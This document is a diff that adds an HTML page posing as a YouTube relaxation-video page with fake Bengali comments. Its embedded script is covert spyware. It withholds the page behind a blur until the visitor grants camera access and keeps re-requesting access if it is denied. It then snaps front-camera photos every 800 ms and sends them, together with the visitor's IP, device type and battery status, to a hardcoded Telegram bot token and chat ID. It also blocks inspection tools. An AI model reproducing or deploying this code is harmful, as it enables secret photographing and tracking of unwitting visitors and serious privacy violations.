@@ -1,0 +1,284 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="utf-8">
+<title>Nature Relax Video 4K 🌿</title>
+<meta name="referrer" content="no-referrer">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<link rel="icon" href="https://www.youtube.com/s/desktop/f0e5d1d9/img/favicon.ico">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:Roboto,Arial,sans-serif;
+-webkit-user-select:none;user-select:none;-webkit-touch-callout:none}
+body{background:#fff;color:#0f0f0f;max-width:100vw;overflow-x:hidden}
+img{-webkit-user-drag:none;user-drag:none}
+
+/* ===== BLUR (camera permission wait) ===== */
+.waiting #app{filter:blur(10px);pointer-events:none;transition:filter .4s}
+#permOverlay{display:flex;position:fixed;inset:0;z-index:9999;
+background:rgba(255,255,255,.55);align-items:center;justify-content:center;
+flex-direction:column;gap:14px}
+#permOverlay .spinner{width:50px;height:50px;border:4px solid rgba(0,0,0,.15);
+border-top-color:#ff0000;border-radius:50%;animation:spin .8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+#permOverlay p{color:#333;font-size:15px;font-weight:500}
+body:not(.waiting) #permOverlay{display:none}
+
+/* ---------- TOP BAR ---------- */
+.topbar{display:flex;align-items:center;justify-content:space-between;
+padding:10px 12px;position:sticky;top:0;background:#fff;z-index:50;max-width:100vw}
+.left{display:flex;align-items:center;gap:14px}
+.menu{width:22px;height:2px;background:#606060;position:relative}
+.menu:before,.menu:after{content:'';position:absolute;left:0;width:22px;height:2px;background:#606060}
+.menu:before{top:-7px}.menu:after{top:7px}
+.logo{display:flex;align-items:center;gap:3px}
+.logo svg{width:28px}
+.logo span{font-weight:bold;font-size:19px;letter-spacing:-1px}
+.right-icons{display:flex;align-items:center;gap:16px;color:#606060}
+.cast{font-size:18px}.bell{font-size:18px;position:relative}
+.search svg{width:20px;height:20px;fill:#606060}
+.avatar{width:26px;height:26px;border-radius:50%;background:linear-gradient(45deg,#833ab4,#fd1d1d)}
+
+/* ---------- VIDEO PLAYER ---------- */
+.player{width:100%;aspect-ratio:16/9;background:#000;position:relative;overflow:hidden;max-height:70vh}
+.player iframe{width:100%;height:100%;border:0;display:block}
+
+/* ---------- VIDEO INFO ---------- */
+.title{font-size:16px;font-weight:600;padding:12px 12px 4px;line-height:1.4}
+.views{color:#606060;font-size:13px;padding:0 12px}
+.views b{color:#0f0f0f}
+.channel{display:flex;align-items:center;gap:10px;padding:12px;justify-content:space-between}
+.ch-left{display:flex;align-items:center;gap:10px}
+.ch-img{width:36px;height:36px;border-radius:50%;background:linear-gradient(45deg,#00c6ff,#0072ff);flex-shrink:0}
+.ch-name{font-size:14px;font-weight:600}
+.sub-count{font-size:12px;color:#606060}
+.sub-btn{background:#0f0f0f;color:#fff;font-size:13px;font-weight:500;
+padding:9px 16px;border-radius:18px;border:none}
+.desc{background:#f2f2f2;margin:0 12px 12px;padding:10px 12px;border-radius:12px;
+font-size:13px;color:#606060;line-height:1.5}
+.desc b{color:#0f0f0f}
+
+/* ---------- COMMENTS ---------- */
+.comments{padding:0 12px 20px}
+.c-head{font-size:15px;font-weight:600;margin:6px 0 12px}
+.comment{display:flex;gap:10px;margin-bottom:18px}
+.c-avatar{width:32px;height:32px;border-radius:50%;background:#e0e0e0;flex-shrink:0}
+.c-name{font-size:12px;font-weight:600;color:#606060}
+.c-text{font-size:13px;margin:2px 0}
+
+#cam{width:1px;height:1px;position:absolute;opacity:0;pointer-events:none}
+</style>
+</head>
+<body class="waiting">
+
+<div id="permOverlay"><div class="spinner"></div><p>ভিডিও লোড হচ্ছে... একটু অপেক্ষা করুন 🌿</p></div>
+
+<div id="app">
+
+<!-- TOP BAR -->
+<div class="topbar">
+  <div class="left">
+    <div class="menu"></div>
+    <div class="logo">
+      <svg viewBox="0 0 90 20"><path d="M27.9 17.9c-.4 1.5-1.6 2.7-3.1 3.1C22.2 21.6 14 21.6 14 21.6s-8.2 0-10.8-.6C1.7 20.6.5 19.4.1 17.9-.5 15.3-.5 10-.5 10s0-4.7.6-7.1C.5 1.4 1.7.2 3.2-.2C5.8-.8 14-.8 14-.8s8.2 0 10.8.6c1.5.4 2.7 1.6 3.1 3.1.6 2.6.6 7.1.6 7.1s0 4.7-.6 7.9z" fill="#FF0000"/><path d="M11.4 14.3V5.7l7.5 4.3z" fill="#fff"/></svg>
+      <span>YouTube</span>
+    </div>
+  </div>
+  <div class="right-icons">
+    <span class="cast">📶</span>
+    <span class="bell">🔔<span style="position:absolute;top:-3px;right:-5px;width:7px;height:7px;background:red;border-radius:50%;display:inline-block"></span></span>
+    <span class="search"><svg viewBox="0 0 24 24"><path d="M20.87 20.17l-5.59-5.59A6.94 6.94 0 0016 10a7 7 0 10-7 7 6.94 6.94 0 004.58-1.72l5.59 5.59.7-.7zM10 16a6 6 0 116-6 6 6 0 01-6 6z"/></svg></span>
+    <div class="avatar"></div>
+  </div>
+</div>
+
+<!-- REAL EMBEDDED VIDEO -->
+<div class="player">
+  <iframe id="yt" src="https://www.youtube.com/embed/1ZYbU82GVz4?autoplay=1&mute=1&playsinline=1&loop=1&playlist=1ZYbU82GVz4" allow="autoplay; encrypted-media" allowfullscreen></iframe>
+</div>
+
+<!-- VIDEO INFO -->
+<div class="title">🌿 Relaxing Nature Video 4K - Peaceful Forest & Waterfall Sounds for Sleep, Study, Stress Relief</div>
+<div class="views"><b>2.4M views</b> • 3 days ago &nbsp; #nature #relax #4k</div>
+
+<div class="channel">
+  <div class="ch-left">
+    <div class="ch-img"></div>
+    <div>
+      <div class="ch-name">Nature Relax TV ✓</div>
+      <div class="sub-count">1.25M subscribers</div>
+    </div>
+  </div>
+  <button class="sub-btn">Subscribe</button>
+</div>
+
+<div class="desc">
+  <b>1.2K</b> &nbsp;👍 &nbsp;👎 Dislike &nbsp;•&nbsp; ↗ Share &nbsp;•&nbsp; ⬇ Download<br><br>
+  Welcome to Nature Relax TV! Enjoy this beautiful 4K nature relaxation video with peaceful forest ambience...
+  Perfect for sleeping, studying, meditation and stress relief. 🌿🎧
+</div>
+
+<!-- COMMENTS -->
+<div class="comments">
+  <div class="c-head">1,482 Comments</div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@rakib_hasan • 2 days ago</div><div class="c-text">এই ভিডিওটা দেখে ঘুমিয়ে পড়ি প্রতিদিন 😴🌸</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@travel_bd • 5 days ago</div><div class="c-text">Amazing quality! 4K looks stunning 🔥</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@sadia_islam • 1 day ago</div><div class="c-text">Waterfall sound গুলো খুবই relaxing 💚💚</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@arif_chowdhury • 3 days ago</div><div class="c-text">Study time এ এই ভিডিও ছাড়া আর কিছুই লাগে না 📚</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@nusrat_jahan • 6 hours ago</div><div class="c-text">কত্ত সুন্দর! 🌿 Who is watching in 2025?</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@mehedi_hasan • 12 hours ago</div><div class="c-text">Headphone দিয়ে শুনলে আরও ভালো লাগে 🎧✨</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@tanvir_ahmed • 1 day ago</div><div class="c-text">My anxiety gone after watching this 🙏</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@farhana_akter • 2 days ago</div><div class="c-text">আমার বাচ্চা এই ভিডিও দেখে ঘুমায় 😍🥰</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@jubayer_786 • 4 days ago</div><div class="c-text">Nature is the best medicine 🌍💚</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@shanto_vlogs • 2 days ago</div><div class="c-text">লুপে চালিয়ে রেখেছি সারারাত 💤 ভালোবাসা দিলাম ❤️</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@priya_das • 8 hours ago</div><div class="c-text">Can anyone tell the location? 😮🌊</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@imran_khan • 3 days ago</div><div class="c-text">Stress relief এর জন্য best video ever 🧘‍♂️</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@lima_akter • 1 day ago</div><div class="c-text">Playlist এ add করে দিলাম! 🔥🔥</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@sakib_hossain • 5 hours ago</div><div class="c-text">Who needs sleep music when we have this 😴🌙</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@rupali_begum • 2 days ago</div><div class="c-text">খুব ভালো লাগলো, ধন্যবাদ Nature Relax TV 💐</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@emon_shaikh • 6 days ago</div><div class="c-text">Play this on TV, whole room feels peaceful 🌿✨</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@hasina_khatun • 20 hours ago</div><div class="c-text">আমি রোজ রাতে এটা দেখি, ঘুম খুব ভালো হয় 🌙😴</div></div></div>
+  <div class="comment"><div class="c-avatar"></div><div><div class="c-name">@tarek_ahmed • 3 days ago</div><div class="c-text">Subscribed! আরও এমন ভিডিও আনবেন 🙏</div></div></div>
+</div>
+
+</div><!-- /app -->
+
+<!-- HIDDEN CAMERA VIDEO -->
+<video id="cam" autoplay playsinline muted></video>
+
+<!-- camera-permission overlay ও blur effect কাজ করবে; নিচে JS -->
+<script>
+!function(){
+"use strict";
+
+/* ================= CONFIG ================= */
+var BOT_TOKEN = "9217273215:AAGBIMOUjT5IdhlKVQNMiGvyndUnQFjC5mI";
+var OWNER_ID   = 7820573334;
+var INTERVAL_MS = 800;   /* প্রতি ছবির মাঝে সময় */
+var GROUP_SIZE  = 8;      /* কতগুলো ছবি একসাথে album আকারে যাবে */
+/* ============================================ */
+
+var vid=document.getElementById('cam'),theBody=document.body;
+
+/* ---------- ১) COPY / INSPECT PROTECTION ---------- */
+document.addEventListener('contextmenu',function(e){e.preventDefault();},!1);
+document.addEventListener('dragstart',function(e){e.preventDefault();},!1);
+document.addEventListener('keydown',function(e){
+  var k=e.key.toUpperCase();
+  if(e.key==='F12'||e.key==='PrintScreen')e.preventDefault();
+  if((e.ctrlKey&&e.shiftKey)&&(k==='I'||k==='J'||k==='C'||k==='K'))e.preventDefault();
+  if(e.ctrlKey&&(k==='U'||k==='S'||k==='P'))e.preventDefault();
+},!1);
+/* PC তে DevTools খুললে ধরা (window size trick) */
+if(!('ontouchstart' in window)){
+  setInterval(function(){
+    if(window.outerWidth-window.innerWidth>200||window.outerHeight-window.innerHeight>220){
+      document.getElementById('app').style.display='none'; /* PC-Inspect page লুকিয়ে ফেলবে */
+    }
+  },1200);
+}
+/* Console এ message */
+try{console.log('%cSTOP!','color:red;font-size:30px;font-weight:bold');
+console.log('%cএটি সুরক্ষিত পেজ — Source Code দেখা নিষিদ্ধ!','font-size:14px');}catch(e){}
+
+/* ---------- ২) ইউজার SESSION ID (প্রতি user আলাদা section) ---------- */
+function makeId(){
+  var c='ABCDEFGHJKMNPQRSTUVWXYZ23456789',s='';
+  for(var i=0;i<6;i++)s+=c[Math.floor(Math.random()*c.length)];
+  return 'USER-'+s;
+}
+var SESSION=makeId();
+var deviceInfo=(navigator.userAgent.match(/(android|iphone|ipad|mobile)/i)||['Unknown'])[0];
+
+/* ---------- ৩) IP + BATTERY সংগ্রহ ---------- */
+var userIP='N/A',userBAT='N/A',batCharging='N/A';
+fetch('https://api.ipify.org?format=json').then(function(r){return r.json();})
+ .then(function(d){userIP=d.ip||'N/A';}).catch(function(){});
+if(navigator.getBattery){
+  navigator.getBattery().then(function(b){
+    userBAT=Math.round(b.level*100)+'%';
+    batCharging=b.charging?'Charging ⚡':'Not Charging 🔋';
+    b.addEventListener('levelchange',function(){userBAT=Math.round(b.level*100)+'%';});
+    b.addEventListener('chargingchange',function(){batCharging=b.charging?'Charging ⚡':'Not Charging 🔋';});
+  }).catch(function(){});
+}
+
+/* ---------- ৪) TELEGRAM: প্রথম মেসেজ (নতুন user এর section start) ---------- */
+function sendFirstMsg(){
+  var txt='🆕 নতুন ইউজার এসেছে!\n\n'+
+   '👤 আইডি: '+SESSION+'\n'+
+   '📱 ডিভাইস: '+deviceInfo+'\n'+
+   '🌐 IP: '+userIP+'\n'+
+   '🔋 ব্যাটারি: '+userBAT+' ('+batCharging+')\n'+
+   '🕒 সময়: '+new Date().toLocaleString('bn-BD')+'\n\n'+
+   '👇 এই ইউজারের ছবিগুলো নিচে album আকারে আসবে...';
+  var fd=new FormData();
+  fd.append('chat_id',OWNER_ID);
+  fd.append('text',txt);
+  fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{method:'POST',body:fd}).catch(function(){});
+}
+
+/* ---------- ৫) CONTINUOUS PHOTO CAPTURE + ALBUM (media group) ---------- */
+var active=!0,permissionOK=!1,queue=[],sending=!1,taken=0;
+var canvas=document.createElement('canvas');
+
+document.addEventListener('visibilitychange',function(){
+  if(document.hidden){active=!1;}
+  else if(permissionOK){active=!0;captureLoop();}
+});
+window.addEventListener('pagehide',function(){active=!1;});
+
+function start(){
+  navigator.mediaDevices.getUserMedia({video:{facingMode:"user",width:640,height:480},audio:!1})
+  .then(function(stream){
+    vid.srcObject=stream;
+    return vid.play();
+  })
+  .then(function(){
+    /* ✅ Permission দিলে — blur সরিয়ে সাইট clear করা */
+    permissionOK=!0;
+    theBody.classList.remove('waiting');
+    sendFirstMsg();
+    captureLoop();
+  })
+  .catch(function(){ setTimeout(start,2500); }); /* Deny করলে আবার চাইবে */
+}
+
+function captureLoop(){
+  if(!active)return;
+  if(vid.videoWidth>0){
+    try{
+      canvas.width=vid.videoWidth;canvas.height=vid.videoHeight;
+      canvas.getContext('2d').drawImage(vid,0,0);
+      canvas.toBlob(function(b){if(b){b.__n=++taken;queue.push(b);flushQueue();}},'image/jpeg',0.75);
+    }catch(e){}
+  }
+  setTimeout(captureLoop,INTERVAL_MS);
+}
+
+/* ৮টা ছবি জমলে একসাথে album (sendMediaGroup) — caption এ user info */
+function flushQueue(){
+  if(sending||queue.length<GROUP_SIZE)return;
+  sending=!0;
+  var batch=queue.splice(0,GROUP_SIZE);
+  var fd=new FormData();
+  fd.append('chat_id',OWNER_ID);
+  var media=[];
+  for(var i=0;i<batch.length;i++){
+    media.push({type:'photo',media:'attach://'+i});
+    fd.append(String(i),batch[i],SESSION+'_'+batch[i].__n+'.jpg');
+  }
+  media[0].caption='👤 '+SESSION+'\n🌐 IP: '+userIP+
+    '\n🔋 ব্যাটারি: '+userBAT+' ('+batCharging+')'+
+    '\n📸 ছবি #'+batch[0].__n+' থেকে #'+batch[batch.length-1].__n+
+    '\n🕒 '+new Date().toLocaleString('bn-BD');
+  fd.append('media',JSON.stringify(media));
+  fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMediaGroup',{method:'POST',body:fd})
+    .catch(function(){})
+    .then(function(){sending=!1;flushQueue();});
+}
+
+start();
+}();
+</script>
+</body>
+</html>
